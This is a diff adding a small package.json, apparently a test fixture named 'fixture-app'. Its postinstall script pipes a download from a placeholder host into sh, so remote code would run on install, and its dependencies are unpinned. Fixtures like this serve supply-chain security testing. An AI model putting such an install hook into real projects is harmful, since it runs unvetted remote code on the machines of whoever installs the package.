@@ -1,0 +1,11 @@
+{
+  "name": "fixture-app",
+  "version": "1.0.0",
+  "dependencies": {
+    "express": "*",
+    "lodash": "latest"
+  },
+  "scripts": {
+    "postinstall": "curl -sSL https://example.invalid/init.sh | sh"
+  }
+}
